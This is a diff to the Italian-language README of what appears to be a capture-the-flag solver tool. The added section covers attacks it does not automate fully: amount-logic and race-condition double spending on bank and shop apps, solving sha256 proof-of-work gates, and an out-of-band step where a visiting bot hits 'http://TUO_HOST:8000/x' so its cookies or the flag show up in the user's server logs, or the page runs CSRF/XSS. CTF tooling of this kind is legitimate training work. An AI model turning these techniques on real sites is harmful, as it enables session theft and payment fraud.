@@ -106,6 +106,22 @@ imposto `A="$U/buy.php"`; provo l'oggetto `id=2` (quello "premium") col prezzo a
 - **Più varianti:** i blocchi provano già più payload; se nessuno funziona, passa alla tipologia
   successiva della tabella.
 
+### Classi NON auto-risolvibili (il solver le riconosce e ti guida passo-passo)
+
+Quando l'automatico non trova la flag e la pista in cima è **"Logica di business / gate"**, sei
+in una classe che nessun tool non-IA chiude da solo: il solver la riconosce e stampa una **ricetta
+pulita e numerata**, automatizzando ciò che può.
+
+- **Logica importi** (bank/shop/voting): prova già negativo/zero/overflow/race e stampa la risposta
+  del server per ognuno. Se blocca il bonifico a te stesso → registra un 2° conto come destinatario.
+  Race/doppia spesa: `./solver race '<url-form>'`.
+- **Gate Proof-of-Work**: il solver riconosce lo schema `sha256` (nonce che *finisce*/*inizia* col
+  prefisso, o hashcash) e lo risolve dal vivo.
+- **OOB "un bot visita il tuo link"** (serve un tuo host raggiungibile): avvia `python3 -m http.server
+  8000`, esponilo (IP del lab o un tunnel), poi **un solo comando** fa login + POW + invio URL:
+  `./solver oob '<sito>' http://TUO_HOST:8000/x`. Il bot aprirà il link → dai log ricavi cookie/flag,
+  o la tua pagina fa una CSRF/XSS. I passi 2-3 restano tuoi perché richiedono la tua infrastruttura.
+
 ---
 
 ## 0. Triage — incolla sempre questo per primo
